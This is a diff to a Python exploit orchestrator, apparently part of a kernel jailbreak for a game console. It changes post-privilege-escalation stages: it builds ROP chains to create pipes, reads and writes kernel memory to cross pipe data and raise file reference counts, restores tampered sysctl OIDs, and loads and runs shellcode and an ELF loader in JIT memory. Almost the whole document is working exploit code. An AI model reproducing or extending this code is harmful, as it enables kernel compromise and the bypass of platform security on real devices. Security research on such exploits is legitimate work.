@@ -632,39 +632,137 @@ class RelapseOrchestrator(RelapseStageMixin):
         print(f'[+] Privilege escalation complete!')
         _phase('priv_esc')
 
-        # ── Post-escalation mega shellcode: cleanup + direct elfldr load ──
-        # Pre-loads elfldr into staging memory, then one shellcode call does
-        # pipes, crossing, fhold, waiter cleanup, ELF loading (JIT+reloc),
-        # IPv6 socket R/W setup, elfldr launch, OID restore, ucred restore.
+        # ── Create + cross pipes via ROP (sysctl R/W) ──
         PAGE_SIZE = 0x4000
-        allproc_addr = self.kbase + self.ko['allproc']
         LK_OFFSETS = self.fw.lk
+        FDS = 0x30
 
+        print(f'\n[*] Creating crossed pipes...')
+        # pipe2 ×2 via ROP
+        r_pipes = self._new_rop()
+        S = self.SCRATCH
+        pipe_buf = S + 0x1D00
+        r_pipes.align()
+        r_pipes.pop_rdi(pipe_buf); r_pipes.pop_rsi(0)
+        r_pipes.call_lk('pipe2')
+        r_pipes.align()
+        r_pipes.pop_rdi(pipe_buf + 8); r_pipes.pop_rsi(0)
+        r_pipes.call_lk('pipe2')
+        bs = r_pipes.tcp_send(16)
+        r_pipes.set(bs, pipe_buf)
+        r_pipes.reload_loop(self._reload_dest(), size=self.RELOAD_SIZE,
+                             conn_fd_loc=self.CONN_FD_LOC)
+        self._send_chain(r_pipes.build(auto_ending=False))
+        pipe_data = _recv_exact(conn, 16)
+        master_rd = struct.unpack_from('<i', pipe_data, 0)[0]
+        master_wr = struct.unpack_from('<i', pipe_data, 4)[0]
+        victim_rd = struct.unpack_from('<i', pipe_data, 8)[0]
+        victim_wr = struct.unpack_from('<i', pipe_data, 12)[0]
+        print(f'  pipes: master=[{master_rd},{master_wr}] victim=[{victim_rd},{victim_wr}]')
+
+        # Read fdt → ofiles
+        fdt = kread64(fd_ptr)
+        ofiles = fdt + 8
+        print(f'  ofiles=0x{ofiles:x}')
+
+        # Cross: master pipe data → victim pipe data
+        mfp = kread64(ofiles + master_rd * FDS)
+        mfd = kread64(mfp)
+        vfp = kread64(ofiles + victim_rd * FDS)
+        vfd = kread64(vfp)
+        kwrite32(mfd + 0x10, vfd & 0xFFFFFFFF)
+        kwrite32(mfd + 0x14, (vfd >> 32) & 0xFFFFFFFF)
+        print(f'  crossing: m_fdata=0x{mfd:x} v_fdata=0x{vfd:x}')
+
+        # fhold all 4 pipe fds
+        for fd_val in [master_rd, master_wr, victim_rd, victim_wr]:
+            fp = kread64(ofiles + fd_val * FDS)
+            cnt_vals = kread32_batch([fp + 0x28])
+            kwrite32(fp + 0x28, cnt_vals[0] + 1)
+        print(f'  fhold complete')
+        _phase('pipe_crossing')
+
+        # ── Restore OIDs via pipe R/W (ROP — no shellcode needed) ──
+        pipe_fds = (master_rd, master_wr, victim_rd, victim_wr)
+        oid_a_kind = self.kbase + ro['oid_a']['kind']
+        oid_a_arg1 = self.kbase + ro['oid_a']['arg1']
+        oid_b_kind = self.kbase + ro['oid_b']['kind']
+        oid_b_arg1 = self.kbase + ro['oid_b']['arg1']
+        cpus_oid = oid_a_kind - 0x1C
+        maxcpus_oid = oid_b_kind - 0x1C
+
+        print(f'[*] Restoring OIDs via pipe R/W...')
+        chain = self.stage_pipe_kw32_batch([
+            (oid_c_kind_addr, ro['oid_original_kind']),
+            (oid_c_arg1_addr, saved_oid_c_arg1[0]),
+            (oid_c_arg1_addr + 4, saved_oid_c_arg1[1]),
+            (maxcpus_oid + 0x58, 0),
+            (maxcpus_oid + 0x5C, 0),
+            (oid_b_kind, ro['oid_original_kind']),
+            (oid_b_arg1, saved_oid_b_arg1[0]),
+            (oid_b_arg1 + 4, saved_oid_b_arg1[1]),
+            (cpus_oid + 0x58, 0),
+            (cpus_oid + 0x5C, 0),
+            (oid_a_kind, ro['oid_original_kind']),
+            (oid_a_arg1, saved_oid_a_arg1[0]),
+            (oid_a_arg1 + 4, saved_oid_a_arg1[1]),
+        ], pipe_fds, verify_addr=oid_a_kind)
+        self._send_chain(chain)
+        oid_verify = _recv_exact(conn, 8)
+        if len(oid_verify) == 8:
+            oid_kind_after = _u64(oid_verify)
+            expected = ro['oid_original_kind']
+            ok = '✓' if (oid_kind_after & 0xFFFFFFFF) == expected else '✗ MISMATCH'
+            print(f'  OID A kind after restore: 0x{oid_kind_after:x} '
+                  f'(expected 0x{expected:x}) {ok}')
+            if (oid_kind_after & 0xFFFFFFFF) != expected:
+                return False, 'OID RESTORE VERIFY FAILED'
+        else:
+            print(f'  OID restore: no verify response ({len(oid_verify)}B)')
+            return False, 'OID RESTORE NO RESPONSE'
+
+        # Confirm sysctl R/W is dead — try a write_test, should fail
+        print(f'  Confirming sysctl R/W is dead...')
+        try:
+            chain = self.stage_write_test('kern.smp.cpus', 0x41414141)
+            self._send_chain(chain)
+            data = _recv_exact(conn, 12, timeout=5)
+            readback = _u32(data, 4) if len(data) >= 8 else 0
+            if readback == 0x41414141:
+                print(f'  ✗ sysctl R/W still alive! OID restore failed')
+                # Undo the test write
+                chain = self.stage_write_test('kern.smp.cpus', _u32(data, 0))
+                self._send_chain(chain)
+                _recv_exact(conn, 12, timeout=5)
+                return False, 'OID RESTORE INCOMPLETE'
+            else:
+                print(f'  ✓ sysctl write rejected (readback=0x{readback:x})')
+        except Exception:
+            print(f'  ✓ sysctl write failed (expected)')
+        _phase('oid_restore')
+
+        # ── Load shellcode + elfldr binaries ──
         print(f'\n[*] Loading shellcode + binaries...')
-        post_esc_entry_off = 0x1B0
+        post_esc_entry_off = 0x263
 
-        # JIT + mmap for shellcode
         sc_pages = max(PAGE_SIZE, (len(post_esc_bin) + POST_RETURN_REPAIR_OFFSET + 0xFFF) & ~0xFFF)
         chain = self.stage_jitshm_create(sc_pages)
         self._send_chain(chain)
         sc_fd = struct.unpack_from('<q', _recv_exact(conn, 8), 0)[0]
         if sc_fd < 0:
             return False, 'POST_ESC JITSHM FAIL'
-
         chain = self.stage_mmap_fd(sc_pages, sc_fd)
         self._send_chain(chain)
         sc_base = _u64(_recv_exact(conn, 8))
         if sc_base == 0 or sc_base == 0xFFFFFFFFFFFFFFFF:
             return False, 'POST_ESC MMAP FAIL'
 
-        # Send shellcode binary
         chain = self.stage_recv_into(sc_base, (len(post_esc_bin) + 0xF) & ~0xF)
         self._send_chain(chain)
         time.sleep(0.005)
         conn.sendall(post_esc_bin.ljust((len(post_esc_bin) + 0xF) & ~0xF, b'\x00'))
         _recv_exact(conn, 4)
 
-        # Pre-load elfldr.elf into RW staging mmap (shellcode parses it)
         staging_pages = (len(elfldr_bin) + PAGE_SIZE - 1) & ~(PAGE_SIZE - 1)
         chain = self.stage_mmap_fd(staging_pages, 0xFFFFFFFF, prot=3, flags=0x1002)
         self._send_chain(chain)
@@ -679,85 +777,40 @@ class RelapseOrchestrator(RelapseStageMixin):
         print(f'  sc=0x{sc_base:x} staging=0x{elfldr_staging:x}')
         _phase('load_binaries')
 
-        # Resolve numeric MIBs from OID structs
-        oid_b_kind = self.kbase + ro['oid_b']['kind']
-        oid_b_arg1 = self.kbase + ro['oid_b']['arg1']
-        oid_a_kind = self.kbase + ro['oid_a']['kind']
-        oid_a_arg1 = self.kbase + ro['oid_a']['arg1']
-        cpus_oid = self.kbase + ro['oid_a']['kind'] - 0x1C
-        maxcpus_oid = self.kbase + ro['oid_b']['kind'] - 0x1C
-
-        mib_vals = kread32_batch([
-            cpus_oid + 0x18,     # cpus oid_number
-            maxcpus_oid + 0x18,  # maxcpus oid_number
-            cpus_oid + 0x08, cpus_oid + 0x0C,  # smp parent ptr
-        ])
-        cpus_num = mib_vals[0]
-        maxcpus_num = mib_vals[1]
-        smp_oid = mib_vals[2] | (mib_vals[3] << 32)
-        smp_num = kread32_batch([smp_oid + 0x18])[0]
-
-        mib_cpus = [1, smp_num, cpus_num, 0]
-        mib_maxcpus = [1, smp_num, maxcpus_num, 0]
-        mib_oidc = list(ro['oid_c']['mib'])
-        mib_oidc_len = len(mib_oidc)
-
-        S = self.SCRATCH
+        # ── Pack mega3 args (pipe R/W layout, no sysctl) ──
         ARGS_ADDR = S + 0x0300
-
-        # Pack mega3 args struct
-        args = bytearray()
-        args += struct.pack('<Q', self.LK + LK_OFFSETS['sysctl'])       # +0x00
-        args += struct.pack('<Q', self.LK + LK_OFFSETS['pipe2'])        # +0x08
-        args += struct.pack('<Q', self.LK + LK_OFFSETS['close'])        # +0x10
-        args += struct.pack('<Q', self.LK + LK_OFFSETS['aio_multi_cancel'])  # +0x18
-        args += struct.pack('<4i', *mib_cpus[:4])                       # +0x20
-        args += struct.pack('<4i', *mib_maxcpus[:4])                    # +0x30
-        oidc_padded = list(mib_oidc) + [0]*(4-len(mib_oidc))
-        args += struct.pack('<4i', *oidc_padded[:4])                    # +0x40
-        args += struct.pack('<IIII', 3, 3, mib_oidc_len, 0)            # +0x50
-        args += struct.pack('<QQ', fd_ptr, found_proc)                  # +0x60
-        args += struct.pack('<II', ro['proc_aio_info'], ro['aio_group']['waiters'])  # +0x70
-        args += struct.pack('<II', ro['oid_original_kind'], 0)            # +0x78: okind, pad
-        args += struct.pack('<QQ', oid_c_kind_addr, oid_c_arg1_addr)    # +0x80
-        args += struct.pack('<II', saved_oid_c_arg1[0], saved_oid_c_arg1[1])  # +0x90
-        args += struct.pack('<QQ', oid_b_kind, oid_b_arg1)              # +0x98
-        args += struct.pack('<II', saved_oid_b_arg1[0], saved_oid_b_arg1[1])  # +0xA8
-        args += struct.pack('<QQ', oid_a_kind, oid_a_arg1)              # +0xB0
-        args += struct.pack('<II', saved_oid_a_arg1[0], saved_oid_a_arg1[1])  # +0xC0
-        args += struct.pack('<II', len(cleanup_ids), len(valid_aio_fds))  # +0xC8
-        # +0xD0: fn_memcpy
-        args += struct.pack('<Q', self.N + self.fw.sn['plt_memcpy'])
-        # +0xD8: elfldr_staging (raw ELF bytes in RW mmap)
-        args += struct.pack('<Q', elfldr_staging)
-        # +0xE0: elfldr_size (u32) + pad (u32)
-        args += struct.pack('<II', len(elfldr_bin), 0)
-        # +0xE8: fn_jitshm_create, +0xF0: fn_mmap
-        args += struct.pack('<Q', self.LK + LK_OFFSETS['jitshm_create'])
-        args += struct.pack('<Q', self.LK + LK_OFFSETS['mmap'])
-        # +0xF8: kernel_data_base
         kernel_data_base = self.kbase + self.ko['kdata_delta']
-        args += struct.pack('<Q', kernel_data_base)
-        # +0x100: fn_dlsym (sceKernelDlsym in libkernel)
-        args += struct.pack('<Q', self.LK + LK_OFFSETS['kernel_dlsym'])
-        # +0x108: ucred address for restore
-        args += struct.pack('<Q', ucred)
-        # +0x110: original ucred values (13 × u32 + 1 pad = 56B → +0x148)
-        for v in orig_ucred:
-            args += struct.pack('<I', v)
-        args += struct.pack('<I', 0)  # pad to +0x148
-        # +0x148: fn_lk_socket, +0x150: fn_lk_setsockopt
-        args += struct.pack('<Q', self.LK + LK_OFFSETS['socket'])
-        args += struct.pack('<Q', self.LK + LK_OFFSETS['setsockopt'])
-        # +0x158: fn_pthread_create, +0x160: fn_pthread_join
-        args += struct.pack('<Q', self.N + self.fw.sn['plt_pthread_create'])
-        args += struct.pack('<Q', self.N + self.fw.sn['plt_pthread_join'])
-        # +0x168: cleanup_ids[]
+
+        args = bytearray()
+        args += struct.pack('<Q', self.LK + LK_OFFSETS['read'])          # +0x00
+        args += struct.pack('<Q', self.LK + LK_OFFSETS['write'])         # +0x08
+        args += struct.pack('<Q', self.LK + LK_OFFSETS['pipe2'])         # +0x10
+        args += struct.pack('<Q', self.LK + LK_OFFSETS['aio_multi_cancel'])  # +0x18
+        args += struct.pack('<Q', self.LK + LK_OFFSETS['close'])         # +0x20
+        args += struct.pack('<Q', self.N + self.fw.sn['plt_memcpy'])     # +0x28
+        args += struct.pack('<Q', self.LK + LK_OFFSETS['socket'])        # +0x30
+        args += struct.pack('<Q', self.LK + LK_OFFSETS['setsockopt'])    # +0x38
+        args += struct.pack('<Q', self.LK + LK_OFFSETS['jitshm_create']) # +0x40
+        args += struct.pack('<Q', self.LK + LK_OFFSETS['mmap'])          # +0x48
+        args += struct.pack('<Q', self.N + self.fw.sn['plt_pthread_create'])  # +0x50
+        args += struct.pack('<Q', self.N + self.fw.sn['plt_pthread_join'])    # +0x58
+        args += struct.pack('<Q', self.LK + LK_OFFSETS['kernel_dlsym'])  # +0x60
+        args += struct.pack('<Q', kernel_data_base)                      # +0x68
+        args += struct.pack('<iiii', master_rd, master_wr, victim_rd, victim_wr)  # +0x70
+        args += struct.pack('<Q', fd_ptr)                                 # +0x80: fd_ptr (mega3 re-derives ofiles via pipe R/W)
+        args += struct.pack('<Q', found_proc)                            # +0x88
+        args += struct.pack('<II', ro['proc_aio_info'], ro['aio_group']['waiters'])  # +0x90
+        args += struct.pack('<Q', elfldr_staging)                        # +0x98
+        args += struct.pack('<I', len(elfldr_bin))                       # +0xA0
+        args += struct.pack('<I', 0)                                     # +0xA4: pad
+        args += struct.pack('<Q', self.N + self.fw.sn['plt_ioctl'])      # +0xA8: fn_ioctl
+        args += struct.pack('<II', len(cleanup_ids), len(valid_aio_fds)) # +0xB0
+        # +0xB8: cleanup_ids[], cleanup_fds[], output
         for cid in cleanup_ids:
             args += struct.pack('<I', cid)
         for fd in valid_aio_fds:
             args += struct.pack('<I', fd)
-        args += b'\x00' * 0x38  # output struct
+        args += b'\x00' * 0x28  # output struct
 
         chain = self.stage_recv_into(ARGS_ADDR, (len(args) + 0xF) & ~0xF)
         self._send_chain(chain)
@@ -770,41 +823,39 @@ class RelapseOrchestrator(RelapseStageMixin):
         self._send_chain(chain)
         sc_stack_top = _u64(_recv_exact(conn, 8)) + SC_STACK
 
-        result_abs_off = 0x168 + len(cleanup_ids) * 4 + len(valid_aio_fds) * 4
+        result_abs_off = 0xB8 + len(cleanup_ids) * 4 + len(valid_aio_fds) * 4
         _phase('send_args')
-        print(f'[*] Running mega shellcode (cleanup + elfldr load + launch)...')
+
+        # ── Run mega3 (pipe R/W: AIO cleanup + IPv6 + elfldr) ──
+        print(f'[*] Running mega shellcode (pipe R/W)...')
         time.sleep(0.05)
         chain = self.stage_call_shellcode(
             sc_base + post_esc_entry_off, ARGS_ADDR,
-            result_offset=result_abs_off, result_size=0x38,
+            result_offset=result_abs_off, result_size=0x28,
             stack_top=sc_stack_top)
         self._send_chain(chain)
-        result_data = _recv_exact(conn, 0x38, timeout=120)
+        result_data = _recv_exact(conn, 0x28, timeout=120)
 
-        master_rd = struct.unpack_from('<i', result_data, 0x00)[0]
-        master_wr = struct.unpack_from('<i', result_data, 0x04)[0]
-        victim_rd = struct.unpack_from('<i', result_data, 0x08)[0]
-        victim_wr = struct.unpack_from('<i', result_data, 0x0C)[0]
-        sc_mfd = _u64(result_data, 0x10)
-        sc_vfd = _u64(result_data, 0x18)
-        sc_zeroed = struct.unpack_from('<i', result_data, 0x20)[0]
-        sc_aio_rv = struct.unpack_from('<i', result_data, 0x24)[0]
-        sc_closed = struct.unpack_from('<i', result_data, 0x28)[0]
-        sc_elfldr_rv = struct.unpack_from('<i', result_data, 0x2C)[0]
-        sc_status = struct.unpack_from('<i', result_data, 0x30)[0]
+        sc_zeroed = struct.unpack_from('<i', result_data, 0x00)[0]
+        sc_aio_rv = struct.unpack_from('<i', result_data, 0x04)[0]
+        sc_closed = struct.unpack_from('<i', result_data, 0x08)[0]
+        sc_elfldr_rv = struct.unpack_from('<i', result_data, 0x0C)[0]
+        sc_status = struct.unpack_from('<i', result_data, 0x10)[0]
+        sc_thread_lo = struct.unpack_from('<I', result_data, 0x14)[0]
+        sc_rwpair0 = struct.unpack_from('<i', result_data, 0x18)[0]
+        sc_rwpair1 = struct.unpack_from('<i', result_data, 0x1C)[0]
+        sc_rwpipe0 = struct.unpack_from('<i', result_data, 0x20)[0]
+        sc_rwpipe1 = struct.unpack_from('<i', result_data, 0x24)[0]
 
-        print(f'  pipes: master=[{master_rd},{master_wr}] victim=[{victim_rd},{victim_wr}]')
-        print(f'  crossing: m_fdata=0x{sc_mfd:x} v_fdata=0x{sc_vfd:x}')
         print(f'  waiters zeroed: {sc_zeroed}/{len(cleanup_ids)}')
         print(f'  AIO cancel rv={sc_aio_rv}, fds closed={sc_closed}')
         print(f'  elfldr rv={sc_elfldr_rv}, status={sc_status}')
+        print(f'  rwpair=[{sc_rwpair0},{sc_rwpair1}] rwpipe=[{sc_rwpipe0},{sc_rwpipe1}]')
         _phase('mega_shellcode')
         if sc_status != 0:
             return False, f'MEGA SHELLCODE FAIL status={sc_status}'
 
-        # mega3 has returned with its sysctl OIDs restored. Its crossed pipe
-        # pair remains open, so restore the ShellCore bounds before finishing.
-        # Keep post_esc.bin unchanged.
+        # ── Restore ShellCore segment via crossed pipes ──
         repair_code_len = (len(repair_bin) + 0xF) & ~0xF
         chain = self.stage_recv_into(sc_base + POST_RETURN_REPAIR_OFFSET,
                                      repair_code_len)
@@ -826,7 +877,6 @@ class RelapseOrchestrator(RelapseStageMixin):
         _recv_exact(conn, 4)
 
         print('[*] Restoring ShellCore segment via crossed pipes...')
-        # stage_call_shellcode aligns the C stack to RSP % 16 == 8.
         chain = self.stage_call_shellcode(
             sc_base + POST_RETURN_REPAIR_OFFSET, ARGS_ADDR,
             result_offset=0x40, result_size=0x18,
